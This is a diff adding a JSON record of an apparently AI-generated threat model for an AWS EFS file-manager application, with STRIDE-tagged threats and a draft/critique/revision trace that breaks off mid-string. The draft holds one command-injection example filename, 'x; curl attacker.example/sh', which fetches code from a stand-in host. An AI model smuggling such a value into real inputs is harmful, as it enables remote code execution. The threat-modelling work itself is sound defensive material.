@@ -1,0 +1,392 @@
+{
+ "system": "efs-filesystem",
+ "setup": "critic",
+ "input": "diagram",
+ "model": "GLM-5.3",
+ "threats": [
+  {
+   "name": "Path traversal escaping the app-enforced user directory, backstopped only by the EFS Access Point root",
+   "components": [
+    "File Manager Function",
+    "EFS Access Point",
+    "EFS Service",
+    "File System Data"
+   ],
+   "description": "The File Manager Function builds paths for list, copy, rename, and upload by concatenating user input onto a per-user directory, so '../' sequences escape that app-enforced directory but remain inside the EFS Access Point's root, which is the only remaining boundary. If the access point's root directory is set to '/' or its POSIX identity owns the File System Data, the same traversal reaches every tenant's files. Gains: cross-user read and overwrite across the shared file system.",
+   "stride": [
+    "Information Disclosure",
+    "Tampering",
+    "Elevation of Privilege"
+   ]
+  },
+  {
+   "name": "Broken per-user authorization (IDOR) in the API Handler Function",
+   "components": [
+    "API Gateway REST API",
+    "API Handler Function",
+    "Cognito User Pool",
+    "File Manager Function"
+   ],
+   "description": "The Cognito User Pool proves who the caller is, but the API Handler Function must separately verify that the requested file or path belongs to that identity before forwarding to the File Manager Function. If it checks only authentication, any registered user enumerates other users' file IDs or paths and invokes read and delete endpoints on their data. Gains: full access to other tenants' files with no exploit of the storage layer needed.",
+   "stride": [
+    "Information Disclosure",
+    "Tampering",
+    "Elevation of Privilege"
+   ]
+  },
+  {
+   "name": "Client-supplied identity trusted by the API Handler Function",
+   "components": [
+    "API Gateway REST API",
+    "API Handler Function",
+    "Cognito User Pool",
+    "File Manager Function"
+   ],
+   "description": "If the API Handler Function derives the acting user from a request header or body field such as userId or email instead of the verified Cognito JWT sub claim, any authenticated user edits that field to act as a victim. The File Manager Function then performs operations on the victim's directory at the attacker's direction. Gains: complete identity spoofing and cross-user file access with a single request modification.",
+   "stride": [
+    "Spoofing",
+    "Elevation of Privilege",
+    "Information Disclosure"
+   ]
+  },
+  {
+   "name": "Direct invocation of the File Manager Function with a forged event",
+   "components": [
+    "File Manager Function",
+    "API Handler Function",
+    "API Gateway REST API"
+   ],
+   "description": "The File Manager Function's invoke event carries the user identity and target path, trusting the API Handler Function to have authorized them. If its function resource policy or IAM policy admits principals beyond the API Handler's role, an attacker invokes it directly with a forged event and skips all per-user authorization. Gains: arbitrary read, write, and delete as any user, bypassing the API Gateway entirely.",
+   "stride": [
+    "Spoofing",
+    "Elevation of Privilege",
+    "Information Disclosure",
+    "Tampering"
+   ]
+  },
+  {
+   "name": "Symlink-following escape in the File Manager Function",
+   "components": [
+    "File Manager Function",
+    "EFS Access Point",
+    "File System Data"
+   ],
+   "description": "A user plants a symlink inside their own directory pointing elsewhere on the File System Data; when the File Manager Function executes copy, move, rename, or delete it follows the link and reads or overwrites files anywhere the shared access-point POSIX identity can reach. Unlike '../' traversal, the path itself is well-formed, so path normalization does not catch it. Gains: cross-tenant tampering and disclosure without any malformed input.",
+   "stride": [
+    "Elevation of Privilege",
+    "Information Disclosure",
+    "Tampering"
+   ]
+  },
+  {
+   "name": "Single shared POSIX identity removes kernel-level tenant isolation",
+   "components": [
+    "EFS Access Point",
+    "File Manager Function",
+    "File System Data",
+    "EFS Service"
+   ],
+   "description": "Every operation from every user flows through the one EFS Access Point as the same uid/gid, so the file system enforces no per-user boundaries and EFS-side telemetry cannot distinguish tenants. Any single authorization bug in the Lambda chain is therefore total compromise of the File System Data. Gains: an amplifier that turns every other flaw in this model into file-system-wide impact.",
+   "stride": [
+    "Elevation of Privilege",
+    "Repudiation"
+   ]
+  },
+  {
+   "name": "Direct EFS mount bypassing the access point via security groups and IAM policy",
+   "components": [
+    "EFS Mount Target 1",
+    "EFS Mount Target 2",
+    "EFS Service",
+    "EFS Access Point",
+    "File Manager Function"
+   ],
+   "description": "If the mount targets' security groups allow a broad VPC CIDR instead of only the File Manager Function's security group, any compromised VPC workload reaches EFS Mount Target 1 and 2 on NFS 2049 and mounts the file system directly, ignoring the access point's root and POSIX confinement. The same escape exists at the IAM layer if the Lambda role or file-system policy omits the elasticfilesystem:AccessPointArnForClientMount condition, permitting a mount of the root itself. Gains: raw file-system access with no application-layer authorization or logging.",
+   "stride": [
+    "Elevation of Privilege",
+    "Information Disclosure"
+   ]
+  },
+  {
+   "name": "Shared-tenant metadata leakage through listing and search",
+   "components": [
+    "File Manager Function",
+    "EFS Access Point",
+    "API Handler Function"
+   ],
+   "description": "All users share one file system behind one access point, so listing or search operations in the File Manager Function that are not strictly scoped to the caller's directory reveal other users' file names, directory structures, and sizes even where contents are protected. Gains: disclosure of sensitive metadata and precise targets for the traversal, IDOR, and symlink attacks above.",
+   "stride": [
+    "Information Disclosure"
+   ]
+  },
+  {
+   "name": "Over-privileged Cognito Identity Pool authenticated role",
+   "components": [
+    "Cognito Identity Pool",
+    "API Gateway REST API",
+    "Web Source Bucket",
+    "EFS Service"
+   ],
+   "description": "The Cognito Identity Pool issues temporary AWS credentials to any authenticated user, and those tokens are extractable from the browser. If the authenticated role is scoped broadly, for example EFS, KMS, or S3 including the Web Source Bucket, the user calls AWS APIs directly, bypassing the API Gateway REST API and all Lambda authorization logic. Gains: direct data-plane access the application never intended to grant.",
+   "stride": [
+    "Elevation of Privilege",
+    "Information Disclosure"
+   ]
+  },
+  {
+   "name": "Ambiguous API Gateway authentication design: identity-pool SigV4 versus user-pool JWT",
+   "components": [
+    "API Gateway REST API",
+    "Cognito Identity Pool",
+    "API Handler Function",
+    "CloudFront Distribution"
+   ],
+   "description": "The diagram shows both the Cognito Identity Pool and IAM roles feeding the API Gateway REST API, and several threats in this model hinge on which path is real, so this assumption must be pinned down. If the API accepts SigV4-signed calls from the identity pool's role, the execute-api resource policy must restrict invocation to that authenticated role and unauthenticated identities must be disabled, or any AWS principal invokes the API Handler Function directly. Gains: authentication and authorization bypass of the entire application path.",
+   "stride": [
+    "Spoofing",
+    "Elevation of Privilege"
+   ]
+  },
+  {
+   "name": "Per-user identity keyed on mutable Cognito attributes",
+   "components": [
+    "Cognito User Pool",
+    "API Handler Function",
+    "File Manager Function"
+   ],
+   "description": "If per-user directories are derived from mutable attributes like email or preferred_username instead of the immutable sub claim, a user edits the attribute in the Cognito User Pool to collide with a victim's directory. The API Handler Function then computes the victim's path for the attacker's requests and the File Manager Function operates on the victim's files. Gains: read and write access to another user's data under a legitimate, verified identity.",
+   "stride": [
+    "Spoofing",
+    "Elevation of Privilege",
+    "Information Disclosure"
+   ]
+  },
+  {
+   "name": "Open self-registration or account takeover in the Cognito User Pool",
+   "components": [
+    "Cognito User Pool",
+    "Cognito Identity Pool",
+    "API Gateway REST API"
+   ],
+   "description": "If the user pool allows open self-registration with a weak password policy or unverified email attributes, an attacker registers a legitimate identity or resets a victim's password and receives valid JWTs that the API Gateway Cognito authorizer accepts. Gains: authenticated access as a trusted user, unlocking every authenticated-user threat in this model.",
+   "stride": [
+    "Spoofing",
+    "Elevation of Privilege"
+   ]
+  },
+  {
+   "name": "JWT validation weaknesses at the Cognito authorizer",
+   "components": [
+    "Cognito User Pool",
+    "API Gateway REST API",
+    "API Handler Function"
+   ],
+   "description": "If the API Gateway Cognito authorizer is bound to the wrong audience or app client, or the API Handler Function performs its own flawed token validation, tokens from a different user pool, an unintended app client, or expired sessions are accepted. Gains: authentication bypass under an arbitrary or stale identity.",
+   "stride": [
+    "Spoofing",
+    "Elevation of Privilege"
+   ]
+  },
+  {
+   "name": "Stored XSS in file listings stealing Cognito tokens",
+   "components": [
+    "CloudFront Distribution",
+    "Web Source Bucket",
+    "Cognito User Pool",
+    "API Gateway REST API",
+    "File System Data"
+   ],
+   "description": "The web client served from the Web Source Bucket renders file names and directory listings returned from EFS, so a user stores a file whose name carries an HTML or script payload that executes in another user's browser when the listing is displayed. The script harvests the Cognito tokens held in the browser and replays them against the API Gateway REST API. Gains: session hijack of any user who views the malicious entry.",
+   "stride": [
+    "Tampering",
+    "Spoofing",
+    "Elevation of Privilege"
+   ]
+  },
+  {
+   "name": "Inline rendering of user-uploaded content from the trusted domain",
+   "components": [
+    "File Manager Function",
+    "API Gateway REST API",
+    "CloudFront Distribution",
+    "File System Data"
+   ],
+   "description": "Downloads returned with attacker-controlled Content-Type or Content-Disposition headers let a user's uploaded HTML or SVG execute in the application's own origin context, or let the trusted domain host malware. This is distinct from the filename-XSS vector because the file content itself is the payload. Gains: stored XSS and highly credible malware distribution.",
+   "stride": [
+    "Tampering",
+    "Spoofing",
+    "Elevation of Privilege"
+   ]
+  },
+  {
+   "name": "CloudFront edge caching of authenticated API responses",
+   "components": [
+    "CloudFront Distribution",
+    "API Gateway REST API",
+    "File System Data"
+   ],
+   "description": "If the CloudFront Distribution's cache policy in front of the API Gateway REST API does not vary on the Authorization header or Cognito token, file listings and downloads returned for one user are cached at the edge and served cross-user. Gains: disclosure of other tenants' file contents and metadata with no exploit beyond shared cache keys.",
+   "stride": [
+    "Information Disclosure"
+   ]
+  },
+  {
+   "name": "Tampering with the Web Source Bucket to serve a malicious frontend",
+   "components": [
+    "Web Source Bucket",
+    "CloudFront Distribution",
+    "Cognito User Pool"
+   ],
+   "description": "If the bucket policy allows public writes or the CloudFront origin access control is misconfigured, an attacker uploads a modified JavaScript bundle that the CloudFront Distribution serves to every visitor. The injected code harvests Cognito ID and access tokens from all users. Gains: mass token theft plus a durable foothold in the client.",
+   "stride": [
+    "Tampering",
+    "Spoofing",
+    "Information Disclosure"
+   ]
+  },
+  {
+   "name": "Resource-exhaustion denial of service against the shared EFS and Lambda backend",
+   "components": [
+    "File Manager Function",
+    "EFS Service",
+    "File System Data",
+    "API Gateway REST API",
+    "API Handler Function"
+   ],
+   "description": "Authenticated users can upload without bound and EFS grows automatically with no default quota, so storage quotas must be explicitly enabled or unbounded uploads fill the File System Data and fail every tenant's writes. Separately, without AWS WAF, per-method throttling, or an execute-api resource policy restricting invocation to the CloudFront distribution, an attacker floods listing and upload endpoints to exhaust Lambda concurrency or hits the API directly. Gains: tenant-wide denial of service and cost amplification.",
+   "stride": [
+    "Denial of Service"
+   ]
+  },
+  {
+   "name": "Repudiation: EFS data-plane actions are unattributable",
+   "components": [
+    "API Gateway REST API",
+    "API Handler Function",
+    "File Manager Function",
+    "EFS Service"
+   ],
+   "description": "EFS data-plane reads and writes through the mount are invisible to CloudTrail, and every operation runs under the single access-point POSIX identity, so storage-side telemetry cannot attribute an action to a user. Attribution rests entirely on API Gateway access logging and Lambda logs keyed to the verified Cognito identity; without them, a user can delete or alter other users' files with no record. Gains: unattributable destruction of shared data and no evidence trail for investigation.",
+   "stride": [
+    "Repudiation",
+    "Tampering"
+   ]
+  },
+  {
+   "name": "Blast radius of the File Manager Function: over-privileged role and broad VPC egress",
+   "components": [
+    "File Manager Function",
+    "EFS Service",
+    "EFS Mount Target 1",
+    "EFS Mount Target 2"
+   ],
+   "description": "The File Manager Function's role needs only narrow elasticfilesystem mount and describe permissions bound by the access-point condition, plus VPC reachability to the mount targets; if it is granted elasticfilesystem:* or broad S3 and KMS rights, any code-execution or SSRF bug in it becomes infrastructure-level compromise. Its security group must likewise restrict egress to the EFS Mount Targets, or code execution pivots laterally to other VPC workloads. Gains: pivot from a file-data bug to reconfiguring EFS and attacking the wider VPC.",
+   "stride": [
+    "Elevation of Privilege"
+   ]
+  }
+ ],
+ "trace": [
+  {
+   "step": "draft",
+   "text": "```json\n{\n  \"threats\": [\n    {\n      \"name\": \"Path traversal escaping the EFS Access Point root\",\n      \"components\": [\"File Manager Function\", \"EFS Access Point\", \"EFS Service\", \"File System Data\"],\n      \"description\": \"The File Manager Function builds file paths from user-supplied input (rename, copy, upload, list operations). If it concatenates that input onto the access point root without normalization, an attacker submits '../' sequences to escape the per-user home directory that the EFS Access Point is meant to confine, reading or overwriting any file on the shared File System Data. This yields cross-user data theft and tampering with every tenant's files.\",\n      \"stride\": [\"Information Disclosure\", \"Tampering\", \"Elevation of Privilege\"]\n    },\n    {\n      \"name\": \"Broken per-user authorization (IDOR) in the API Handler Function\",\n      \"components\": [\"API Gateway REST API\", \"API Handler Function\", \"Cognito User Pool\", \"File Manager Function\"],\n      \"description\": \"Cognito proves who the caller is, but the API Handler Function must separately verify that the requested file or path belongs to that identity. If it only checks 'is authenticated', any registered user enumerates other users' file IDs or paths and invokes read/delete endpoints on their data through the File Manager Function. Gains: full access to other users' files with no exploit of the storage layer needed.\",\n      \"stride\": [\"Information Disclosure\", \"Tampering\", \"Elevation of Privilege\"]\n    },\n    {\n      \"name\": \"OS command injection in file operations\",\n      \"components\": [\"File Manager Function\", \"EFS Access Point\", \"File System Data\"],\n      \"description\": \"File operations such as archive extraction, checksums, or thumbnailing often shell out to OS utilities using user-controlled filenames. A crafted name like 'x; curl attacker.example/sh' executes arbitrary commands inside the File Manager Function, which has the entire EFS file system mounted and carries the Lambda execution role's credentials. Gains: remote code execution, wholesale file system compromise, and credentials for lateral movement.\",\n      \"stride\": [\"Tampering\", \"Elevation of Privilege\", \"Information Disclosure\"]\n    },\n    {\n      \"name\": \"EFS Access Point misconfiguration removes the last isolation boundary\",\n      \"components\": [\"EFS Access Point\", \"EFS Service\", \"File Manager Function\"],\n      \"description\": \"The access point is the only mechanism confining the File Manager Function to a subdirectory via its root directory path and POSIX user/group settings. If the root is set to '/' or the POSIX identity maps to a UID owning everything, every operation executes with file-system-wide scope, so any single authorization bug in the Lambda exposes all users' data. Gains: elimination of tenant isolation at the storage layer.\",\n      \"stride\": [\"Elevation of Privilege\", \"Information Disclosure\"]\n    },\n    {\n      \"name\": \"Over-privileged Cognito Identity Pool authenticated role\",\n      \"components\": [\"Cognito Identity Pool\", \"API Gateway REST API\", \"Web Source Bucket\"],\n      \"description\": \"The Cognito Identity Pool issues temporary AWS credentials to any authenticated user. If the authenticated role is scoped broadly (e.g., s3:* on the Web Source Bucket or EFS/KMS APIs), a user extracts those tokens from the browser and calls AWS APIs directly, bypassing the API Gateway and all Lambda authorization logic. Gains: direct data-plane access the application never intended to grant.\",\n      \"stride\": [\"Elevation of Privilege\", \"Information Disclosure\"]\n    },\n    {\n      \"name\": \"Open self-registration or account takeover in the Cognito User Pool\",\n      \"components\": [\"Cognito User Pool\", \"Cognito Identity Pool\", \"API Gateway REST API\"],\n      \"description\": \"If the user pool allows open sign-up with a weak password policy or unverified email attributes, an attacker registers a legitimate identity or resets a victim's password and receives valid JWTs that the API Gateway Cognito authorizer accepts. Gains: authenticated access to the file manager as a trusted user, unlocking every authenticated-user attack in this model.\",\n      \"stride\": [\"Spoofing\", \"Elevation of Privilege\"]\n    },\n    {\n      \"name\": \"Stored XSS in file listings stealing Cognito tokens\",\n      \"components\": [\"CloudFront Distribution\", \"Web Source Bucket\", \"Cognito User Pool\", \"API Gateway REST API\", \"File System Data\"],\n      \"description\": \"The web client renders file names and directory listings served from EFS, so a user can store a file named with an HTML/JS payload (e.g., an img onerror handler) that executes in another user's browser when the listing is displayed. The script harvests the Cognito tokens held in the browser and replays them against the API Gateway REST API. Gains: session hijack of any user who views the malicious entry.\",\n      \"stride\": [\"Tampering\", \"Spoofing\", \"Elevation of Privilege\"]\n    },\n    {\n      \"name\": \"Tampering with the Web Source Bucket to serve a malicious frontend\",\n      \"components\": [\"Web Source Bucket\", \"CloudFront Distribution\"],\n      \"description\": \"If the bucket policy allows public writes or the CloudFront origin access control is misconfigured, an attacker uploads a modified JavaScript bundle that the CloudFront Distribution then serves to every visitor. The injected code harvests Cognito ID and access tokens from all users, giving the attacker persistent authenticated API access as those users. Gains: mass token theft plus a durable foothold in the client.\",\n      \"stride\": [\"Tampering\", \"Spoofing\", \"Information Disclosure\"]\n    },\n    {\n      \"name\": \"Direct EFS mount bypassing the access point via permissive mount target security groups\",\n      \"components\": [\"EFS Mount Target 1\", \"EFS Mount Target 2\", \"EFS Service\", \"File Manager Function\"],\n      \"description\": \"The mount targets' security groups define who can reach EFS over NFS (port 2049). If they allow a wide VPC CIDR instead of only the File Manager Function's security group, any compromised or attacker-launched instance in the VPC mounts the file system directly, ignoring the EFS Access Point's root and POSIX confinement. Gains: raw file-system access with no application-layer logging or authorization.\",\n      \"stride\": [\"Elevation of Privilege\", \"Information Disclosure\", \"Spoofing\"]\n    },\n    {\n      \"name\": \"Storage exhaustion and decompression bombs against EFS\",\n      \"components\": [\"File Manager Function\", \"EFS Service\", \"File System Data\"],\n      \"description\": \"Authenticated users can upload files and request archive extraction, so a small zip bomb or unbounded uploads fill the EFS file system, causing every user's writes to fail and Lambda operations to time out. EFS scales automatically with no built-in quota, so the attack also drives runaway storage costs. Gains: service-wide denial of service for all tenants.\",\n      \"stride\": [\"Denial of Service\"]\n    },\n    {\n      \"name\": \"No WAF, throttling, or origin lock-down on the API Gateway\",\n      \"components\": [\"API Gateway REST API\", \"API Handler Function\", \"CloudFront Distribution\"],\n      \"description\": \"Without AWS WAF, per-method throttling, or a resource policy restricting invocation to the CloudFront distribution, an attacker floods listing and upload endpoints to exhaust Lambda concurrency, or hits the execute-api URL directly to bypass edge controls. Gains: cheap denial of service for all users plus cost amplification against the account.\",\n      \"stride\": [\"Denial of Service\"]\n    },\n    {\n      \"name\": \"Repudiation: no audit trail for file operations\",\n      \"components\": [\"API Gateway REST API\", \"API Handler Function\", \"File Manager Function\", \"EFS Service\"],\n      \"description\": \"EFS data-plane reads and writes through the mount are not captured by default, and if API Gateway access logging and structured Lambda logging are not enabled, a malicious user can delete or alter other users' files with no record of who performed the action. Gains: unattributable destruction of shared data and no evidence trail for investigation.\",\n      \"stride\": [\"Repudiation\", \"Tampering\"]\n    },\n    {\n      \"name\": \"Over-privileged Lambda execution roles\",\n      \"components\": [\"File Manager Function\", \"API Handler Function\", \"EFS Service\"],\n      \"description\": \"The File Manager Function's role needs only narrow elasticfilesystem mount/describe permissions plus VPC networking; if it is granted elasticfilesystem:* or broad S3/KMS rights, any code-execution or SSRF bug in it becomes a far larger blast radius. An attacker who achieves RCE can pivot with those credentials to reconfigure EFS or attack other resources. Gains: infrastructure-level control well beyond file data.\",\n      \"stride\": [\"Elevation of Privilege\"]\n    },\n    {\n      \"name\": \"Unencrypted EFS data or weak KMS key policy\",\n      \"components\": [\"EFS Service\", \"File System Data\", \"EFS Mount Target 1\", \"EFS Mount Target 2\"],\n      \"description\": \"If the file system is created without encryption at rest, or with a KMS key whose policy is overly broad, anyone who can access backups or compromise key usage can read all users' data in bulk. NFS traffic between the Lambda and the mount targets must also enforce TLS to prevent in-transit interception. Gains: wholesale disclosure of every tenant's files.\",\n      \"stride\": [\"Information Disclosure\"]\n    },\n    {\n      \"name\": \"JWT validation weaknesses at the Cognito authorizer\",\n      \"components\": [\"Cognito User Pool\", \"API Gateway REST API\", \"API Handler Function\"],\n      \"description\": \"If the API Gateway Cognito authorizer is bound to the wrong audience or app client, or the API Handler Function performs its own flawed token validation, tokens from a different user pool, an unintended app client, or expired sessions are accepted. Gains: authentication bypass under an arbitrary or stale identity.\",\n      \"stride\": [\"Spoofing\", \"Elevation of Privilege\"]\n    },\n    {\n      \"name\": \"Origin bypass of the CloudFront Distribution\",\n      \"components\": [\"CloudFront Distribution\", \"API Gateway REST API\", \"Web Source Bucket\"],\n      \"description\": \"If the Web Source Bucket is publicly readable and the API Gateway has no resource policy limiting invocation to the CloudFront distribution, attackers interact with both origins directly, skipping any edge controls such as WAF or geo-restriction. Gains: bypass of perimeter defenses and direct enumeration or abuse of the backend API and bucket.\",\n      \"stride\": [\"Information Disclosure\", \"Spoofing\"]\n    },\n    {\n      \"name\": \"Shared-tenant metadata leakage through listing and search\",\n      \"components\": [\"File Manager Function\", \"EFS Access Point\", \"API Handler Function\"],\n      \"description\": \"All users share one file system behind one access point, so listing or search operations that are not strictly scoped can reveal other users' file names, directory structures, and sizes even when file contents are protected. Gains: disclosure of sensitive metadata and precise targets for the IDOR and path traversal attacks above.\",\n      \"stride\": [\"Information Disclosure\"]\n    },\n    {\n      \"name\": \"Secrets and verbose error leakage from the Lambda functions\",\n      \"components\": [\"API Handler Function\", \"File Manager Function\", \"API Gateway REST API\"],\n      \"description\": \"If credentials such as the Cognito app client secret or KMS key references are stored in Lambda environment variables, and stack traces are returned to the client because API Gateway lacks error-response mapping, attackers extract them from verbose error responses. Gains: reusable credentials for direct API or AWS access outside the intended flow.\",\n      \"stride\": [\"Information Disclosure\"]\n    }\n  ]\n}\n```",
+   "usage": {
+    "prompt_tokens": 959,
+    "completion_tokens": 6411,
+    "total_tokens": 7370,
+    "prompt_tokens_details": {
+     "cached_tokens": 0
+    },
+    "completion_tokens_details": {
+     "reasoning_tokens": 3948
+    }
+   },
+   "finish": "stop"
+  },
+  {
+   "step": "critique",
+   "text": "",
+   "usage": {
+    "prompt_tokens": 3264,
+    "completion_tokens": 16000,
+    "total_tokens": 19264,
+    "prompt_tokens_details": {
+     "cached_tokens": 0
+    },
+    "completion_tokens_details": {
+     "reasoning_tokens": 16000
+    }
+   },
+   "finish": "length"
+  },
+  {
+   "step": "critique_long",
+   "text": "```json\n{\n  \"generic\": [\n    \"No WAF, throttling, or origin lock-down on the API Gateway\",\n    \"Repudiation: no audit trail for file operations\",\n    \"Over-privileged Lambda execution roles\",\n    \"Unencrypted EFS data or weak KMS key policy\",\n    \"Secrets and verbose error leakage from the Lambda functions\",\n    \"JWT validation weaknesses at the Cognito authorizer\",\n    \"Open self-registration or account takeover in the Cognito User Pool\",\n    \"Origin bypass of the CloudFront Distribution\"\n  ],\n  \"unsupported\": [\n    \"OS command injection in file operations\"\n  ],\n  \"missing\": [\n    \"Symlink-following escape: a user plants a symlink inside their own directory; copy/move/delete/rename in the File Manager Function follows it and reads or overwrites files anywhere the shared access-point POSIX identity can reach on the File System Data - a confinement escape distinct from '../' string traversal.\",\n    \"Client-supplied identity: if the API Handler Function derives the user from a request header or body field instead of the verified Cognito JWT sub or SigV4 caller identity, any authenticated user spoofs another user by editing that field.\",\n    \"Direct invocation of the File Manager Function: its invoke event carries the user identity and path; if its function resource policy or IAM allows principals beyond the API Handler's role, an attacker invokes it with a forged event and skips all per-user authorization.\",\n    \"IAM-level access point bypass: if the File Manager Function's role or the EFS file system policy lacks the access-point ARN mount condition (elasticfilesystem:AccessPointArnForClientMount), the file system root can be mounted directly, making access-point confinement optional - the IAM counterpart of the mount-target security group threat.\",\n    \"CloudFront edge caching of authenticated API responses: file listings and downloads cached at the edge and served cross-user when the cache policy does not vary on the Authorization header or token.\",\n    \"Identity keyed on mutable Cognito attributes: if per-user directories are derived from email or preferred_username, a user edits the attribute to collide with a victim's directory and reads or writes their files.\",\n    \"Inline rendering of user-uploaded content: downloads returned with attacker-controlled Content-Type/Content-Disposition from the trusted domain enable stored XSS and malware hosting, a distinct vector from the filename-XSS item.\",\n    \"API Gateway IAM-auth scope: the diagram shows the Cognito Identity Pool feeding the API Gateway; if the API accepts SigV4 from it, the execute-api resource policy must restrict invocation to the authenticated role and unauthenticated identities must be disabled, or any AWS principal can call the API directly.\",\n    \"Single shared POSIX identity: every operation through the one EFS Access Point runs as the same uid/gid, so there is no kernel-level per-user isolation or attribution - any app-layer authorization bug is total compromise, and EFS-side telemetry cannot distinguish users.\",\n    \"Lambda VPC egress: the File Manager Function must run in the VPC to reach EFS Mount Target 1 and 2; if its security group allows broad egress, code execution in it pivots laterally to the mount targets and other VPC workloads.\"\n  ],\n  \"notes\": \"The core of the draft is strong and genuinely architecture-specific: path traversal, IDOR, access-point confinement, mount-target exposure, and shared-tenant metadata leakage are the right center of gravity, and the Cognito Identity Pool credential-exfiltration item is the one Cognito threat worth keeping because the diagram shows the identity pool in the API call path. The eight items listed under generic are not wrong, but they are cloud/Cognito/CloudFront checklist boilerplate that would appear in almost any AWS threat model; keep them only if each is sharpened with this system's specifics - for example, the repudiation item should state that EFS data-plane operations are invisible to CloudTrail and all run under one POSIX identity, so attribution rests entirely on API Gateway access logs and Lambda logs keyed to the verified identity. 'OS command injection' is unsupported as written: nothing in the architecture extracts archives, computes checksums, or generates thumbnails, and a Python Lambda would use native file APIs - condition it on code evidence or drop it; the same unsupported premise underpins the decompression-bomb half of the storage-exhaustion item (the unbounded-upload half stands, and EFS storage quotas are now available as a mitigation). Two precision fixes: the access point confines at its root, not at a per-user home, so '../' escapes the app-enforced user directory but stays inside the access-point root - merging that item with the access-point-misconfiguration item would make the two boundaries clear; and the mount-target item's 'attacker-launched instance' presumes an existing VPC foothold, so state the realistic variant (any compromised VPC workload). Finally, record the authentication-design assumption - user-pool JWT authorizer versus identity-pool SigV4 - because the diagram shows both the identity pool and IAM roles feeding API Gateway and several existing and missing threats hinge on which path is real; lower-priority additions include the AWS Backup vault for EFS as a bulk exfiltration path and authorizer-cache key confusion if a custom Lambda authorizer is used.\"\n}\n```",
+   "usage": {
+    "completion_tokens": 16641,
+    "prompt_tokens": 3264,
+    "total_tokens": 19905,
+    "completion_tokens_details": {
+     "accepted_prediction_tokens": null,
+     "audio_tokens": null,
+     "reasoning_tokens": 15555,
+     "rejected_prediction_tokens": null
+    },
+    "prompt_tokens_details": {
+     "audio_tokens": null,
+     "cached_tokens": 64
+    },
+    "prompt_cache_hit_tokens": 64,
+    "prompt_cache_miss_tokens": 3200,
+    "reasoning_tokens": 15555
+   },
+   "finish": "stop"
+  },
+  {
+   "step": "revise",
+   "text": "",
+   "usage": {
+    "completion_tokens": 16000,
+    "prompt_tokens": 4346,
+    "total_tokens": 20346,
+    "completion_tokens_details": {
+     "accepted_prediction_tokens": null,
+     "audio_tokens": null,
+     "reasoning_tokens": 16000,
+     "rejected_prediction_tokens": null
+    },
+    "prompt_tokens_details": {
+     "audio_tokens": null,
+     "cached_tokens": 3136
+    },
+    "prompt_cache_hit_tokens": 3136,
+    "prompt_cache_miss_tokens": 1210,
+    "reasoning_tokens": 16000
+   },
+   "finish": "length"
+  },
+  {
+   "step": "revise_long",
+   "text": "```json\n{\n  \"threats\": [\n    {\n      \"name\": \"Path traversal escaping the app-enforced user directory, backstopped only by the EFS Access Point root\",\n      \"components\": [\"File Manager Function\", \"EFS Access Point\", \"EFS Service\", \"File System Data\"],\n      \"description\": \"The File Manager Function builds paths for list, copy, rename, and upload by concatenating user input onto a per-user directory, so '../' sequences escape that app-enforced directory but remain inside the EFS Access Point's root, which is the only remaining boundary. If the access point's root directory is set to '/' or its POSIX identity owns the File System Data, the same traversal reaches every tenant's files. Gains: cross-user read and overwrite across the shared file system.\",\n      \"stride\": [\"Information Disclosure\", \"Tampering\", \"Elevation of Privilege\"]\n    },\n    {\n      \"name\": \"Broken per-user authorization (IDOR) in the API Handler Function\",\n      \"components\": [\"API Gateway REST API\", \"API Handler Function\", \"Cognito User Pool\", \"File Manager Function\"],\n      \"description\": \"The Cognito User Pool proves who the caller is, but the API Handler Function must separately verify that the requested file or path belongs to that identity before forwarding to the File Manager Function. If it checks only authentication, any registered user enumerates other users' file IDs or paths and invokes read and delete endpoints on their data. Gains: full access to other tenants' files with no exploit of the storage layer needed.\",\n      \"stride\": [\"Information Disclosure\", \"Tampering\", \"Elevation of Privilege\"]\n    },\n    {\n      \"name\": \"Client-supplied identity trusted by the API Handler Function\",\n      \"components\": [\"API Gateway REST API\", \"API Handler Function\", \"Cognito User Pool\", \"File Manager Function\"],\n      \"description\": \"If the API Handler Function derives the acting user from a request header or body field such as userId or email instead of the verified Cognito JWT sub claim, any authenticated user edits that field to act as a victim. The File Manager Function then performs operations on the victim's directory at the attacker's direction. Gains: complete identity spoofing and cross-user file access with a single request modification.\",\n      \"stride\": [\"Spoofing\", \"Elevation of Privilege\", \"Information Disclosure\"]\n    },\n    {\n      \"name\": \"Direct invocation of the File Manager Function with a forged event\",\n      \"components\": [\"File Manager Function\", \"API Handler Function\", \"API Gateway REST API\"],\n      \"description\": \"The File Manager Function's invoke event carries the user identity and target path, trusting the API Handler Function to have authorized them. If its function resource policy or IAM policy admits principals beyond the API Handler's role, an attacker invokes it directly with a forged event and skips all per-user authorization. Gains: arbitrary read, write, and delete as any user, bypassing the API Gateway entirely.\",\n      \"stride\": [\"Spoofing\", \"Elevation of Privilege\", \"Information Disclosure\", \"Tampering\"]\n    },\n    {\n      \"name\": \"Symlink-following escape in the File Manager Function\",\n      \"components\": [\"File Manager Function\", \"EFS Access Point\", \"File System Data\"],\n      \"description\": \"A user plants a symlink inside their own directory pointing elsewhere on the File System Data; when the File Manager Function executes copy, move, rename, or delete it follows the link and reads or overwrites files anywhere the shared access-point POSIX identity can reach. Unlike '../' traversal, the path itself is well-formed, so path normalization does not catch it. Gains: cross-tenant tampering and disclosure without any malformed input.\",\n      \"stride\": [\"Elevation of Privilege\", \"Information Disclosure\", \"Tampering\"]\n    },\n    {\n      \"name\": \"Single shared POSIX identity removes kernel-level tenant isolation\",\n      \"components\": [\"EFS Access Point\", \"File Manager Function\", \"File System Data\", \"EFS Service\"],\n      \"description\": \"Every operation from every user flows through the one EFS Access Point as the same uid/gid, so the file system enforces no per-user boundaries and EFS-side telemetry cannot distinguish tenants. Any single authorization bug in the Lambda chain is therefore total compromise of the File System Data. Gains: an amplifier that turns every other flaw in this model into file-system-wide impact.\",\n      \"stride\": [\"Elevation of Privilege\", \"Repudiation\"]\n    },\n    {\n      \"name\": \"Direct EFS mount bypassing the access point via security groups and IAM policy\",\n      \"components\": [\"EFS Mount Target 1\", \"EFS Mount Target 2\", \"EFS Service\", \"EFS Access Point\", \"File Manager Function\"],\n      \"description\": \"If the mount targets' security groups allow a broad VPC CIDR instead of only the File Manager Function's security group, any compromised VPC workload reaches EFS Mount Target 1 and 2 on NFS 2049 and mounts the file system directly, ignoring the access point's root and POSIX confinement. The same escape exists at the IAM layer if the Lambda role or file-system policy omits the elasticfilesystem:AccessPointArnForClientMount condition, permitting a mount of the root itself. Gains: raw file-system access with no application-layer authorization or logging.\",\n      \"stride\": [\"Elevation of Privilege\", \"Information Disclosure\"]\n    },\n    {\n      \"name\": \"Shared-tenant metadata 